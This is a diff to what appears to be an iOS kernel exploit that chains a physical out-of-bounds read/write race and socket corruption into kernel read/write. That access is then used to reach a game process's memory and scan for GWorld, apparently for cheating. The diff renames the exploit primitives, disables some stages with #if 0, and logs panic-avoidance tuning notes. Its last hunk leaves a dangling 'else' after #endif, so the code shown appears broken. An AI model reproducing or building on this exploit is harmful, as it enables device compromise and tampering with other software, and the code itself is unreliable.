@@ -112,7 +112,7 @@ kern_return_t pe_v1(void) {
     // 2 pages since first one is "in bounds" and the second one will be replaced with
     // a non-contiguous page in the race (hopefully)
     uint64_t contiguous_mapping_size = 2 * vm_page_size;
-    kern_return_t init_kr = initialize_physical_read_write(contiguous_mapping_size);
+    kern_return_t init_kr = cs_init(contiguous_mapping_size);
     if (init_kr != KERN_SUCCESS) {
         LOG_ERR("pe_v1: 物理连续映射建立失败: %s (%d)", mach_error_string(init_kr), init_kr);
         free(read_buffer);
@@ -152,11 +152,11 @@ kern_return_t pe_v1(void) {
         /*
          * BUILD 52（卡点 A 的唯一变量）：
          * give_up 是粘滞标志，旧版一旦被 free 线程置位就永久短路
-         * physical_oob_read_mo / physical_oob_write_mo，而且入口不打日志。
+         * cs_read / cs_write，而且入口不打日志。
          * 每轮开始前清零，让「上一轮被判定不可用」不影响本轮。
          * 这行日志同时给出 free_ready，用来区分「gate 短路」与「线程已死」。
          */
-        physical_oob_gate_reset("pe_v1 round start");
+        cs_gate_reset("pe_v1 round start");
         if (round > 0) {
             usleep(800 * 1000);   /* 两轮之间冷却 0.8s，让 socket/映射状态沉淀一下 */
         }
@@ -265,7 +265,7 @@ kern_return_t pe_v1(void) {
                 }
                 // memory_object -> memory entry at search_mapping_address (VM_FLAGS_ANYWHERE | VM_FLAGS_RANDOM_ADDR)
                 // oob_size -> 0xf00, oob_offset -> 0x100
-                kr = physical_oob_read_mo(memory_object, seeking_offset, g_ctx.oob_size, g_ctx.oob_offset, read_buffer);
+                kr = cs_read(memory_object, seeking_offset, g_ctx.oob_size, g_ctx.oob_offset, read_buffer);
                 if (kr == KERN_SUCCESS) {
                     // LOG_DEBUG("Finding and corrupting socket...");
                     if (find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, &target_inp_gencnt_count, false) == KERN_SUCCESS) {
@@ -676,7 +676,8 @@ static void clearsword_vm_stage(uint64_t game_map) {
     LOG_K("=== 阶段 F: 已跳过（VM_BUILD28_ALLOW_WRITE=0，只读模式）===");
 #endif
 
-    /* ---------- 阶段 G（BUILD 29）：Mach-O 头 + 段表 ---------- */
+    #if 0  /* BUILD 61: 阶段 G（段表打印）已裁掉 */
+/* ---------- 阶段 G（BUILD 29）：Mach-O 头 + 段表 ---------- */
     if (got) {
         LOG_K("");
         LOG_K("=== 阶段 G: Mach-O 头 + 段表（多页读验证）===");
@@ -737,6 +738,8 @@ static void clearsword_vm_stage(uint64_t game_map) {
             }
         }
     }
+
+    #endif
 
     /* ---------- 阶段 H（BUILD 35）：任意偏移窗口 + GWorld 扫描 ---------- */
     if (got) {
@@ -828,9 +831,9 @@ int clearsword_run(void) {
     ds_log_open_file();
 
     /* 版本标记：一眼确认装的是哪个包 */
-    LOG_K("################ BUILD 60 · STABLE ################");
-    LOG_K("# build: 60-stable  oob=0xf00 offset=0x100 map-budget=200000  （= BUILD55 配置）");
-    LOG_K("# 稳定基线：11 次真机 (+BUILD53/54/55) 连续 0 panic，不要改窗口参数");
+    LOG_K("################ BUILD 61 ################");
+    LOG_K("# build: 61  cs-min  oob=0xf00 spin=2M retry=8 mapfail=exit  no-xpf/no-stageG");
+    LOG_K("# 精简版：只保留 OOB->KRW->proc->vm_map->GWorld 链路，其余模块已裁掉");
     LOG_K("# fix15: 回退 BUILD59 的 iov 平移与 offset 轮换，回到 BUILD55 固定窗口");
     LOG_K("# fix14: iov_base/文件offset 跟着 oob_offset 移动（BUILD58 四次 4/4 崩：offset 越大写量越大）");
     LOG_K("# fix13: oob_offset 4 选 1 轮换（窗口大小固定 0xf00，多次运行叠加覆盖整页）");
@@ -840,7 +843,7 @@ int clearsword_run(void) {
     LOG_K("# fix9: 单轮 map 预算 20000->100000（BUILD53 五次实测 0.06% 换页率，20000 只覆盖 46~219KB）");
     LOG_K("# fix8: 单轮 mach_vm_map 预算（BUILD52 五次真机 5/5 都在 OOB 阶段 panic）");
     LOG_K("# fix7: give_up 从进程级死刑改为轮次级信号（free 线程常驻 + 每轮 gate reset）");
-    LOG_K("#       卡点 A 根因：写原语入口被 give_up 静默短路，日志无任何 physical_oob_write_mo 错误行");
+    LOG_K("#       卡点 A 根因：写原语入口被 give_up 静默短路，日志无任何 cs_write 错误行");
     LOG_K("# features: lara vm.m 移植（vmgetptr + vmcreateshmemwithobj）");
     LOG_K("#         + 多页窗口读 vm_map_window / vm_read_remote");
     LOG_K("#         + 阶段 G：游戏 Mach-O 头 + LC_SEGMENT_64 段表");
@@ -1057,6 +1060,7 @@ int clearsword_run(void) {
                  * 用 lara 的 libxpf（现成方案）解析 kernelcache 拿符号。
                  * 不再自己扫内存 / 猜偏移。首次运行会下载 ~18MB kernelcache。
                  */
+                #if 0  /* BUILD 61: xpf/kernelcache 符号解析已裁掉 */
                 if (xpf_bridge_init()) {
                     if (xpf_bridge_ensure_kernelcache() && xpf_bridge_start()) {
                         /*
@@ -1167,7 +1171,9 @@ int clearsword_run(void) {
                     } else {
                         LOG_ERR("xpf 解析失败（kernelcache 下载或加载问题）");
                     }
-                } else {
+                }
+#endif
+                 else {
                     LOG_ERR("xpf_bridge 初始化失败（dylib 是否在 IPA 里？）");
                 }
 
